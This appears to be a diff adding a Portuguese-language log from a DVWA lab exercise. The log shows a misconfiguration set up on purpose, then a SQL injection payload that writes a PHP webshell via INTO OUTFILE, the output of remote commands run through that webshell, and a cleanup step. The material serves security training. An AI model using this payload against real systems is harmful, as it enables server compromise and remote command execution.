@@ -1,0 +1,26 @@
+===== PREPARACAO DO CENARIO (misconfig) =====
+Concedendo FILE ao usuario da aplicacao e publicando o destino via symlink...
+
+===== LOGIN DVWA =====
+
+===== TENTATIVA 4 (BONUS) - SQLi -> webshell =====
+Payload:
+  -1' UNION SELECT '<?php system($_GET["c"]); ?>', '' INTO OUTFILE '/run/mysqld/dvwa-cmd.php'-- -
+
+Arquivo criado no servidor (destino em /run/mysqld):
+-rw-r--r-- 1 mysql mysql 30 Nov 17 17:05 /run/mysqld/dvwa-cmd.php
+Link publico no webroot:
+lrwxrwxrwx 1 root root 24 Nov 17 17:05 /var/www/html/dvwa/hackable/uploads/cmd.php -> /run/mysqld/dvwa-cmd.php
+
+Execucao remota de comandos via webshell:
+  c=id            -> uid=33(www-data) gid=33(www-data) groups=33(www-data)
+	
+  c=hostname      -> kali
+	
+  c=whoami        -> www-data
+	
+  c=uname -a      -> Linux kali 7.1.5+kali-cloud-arm64 #1 SMP PREEMPT Kali 7.1.5-1kali1 (2026-07-29) aarch64 GNU/Linux
+	
+
+Limpando o webshell...
+OK
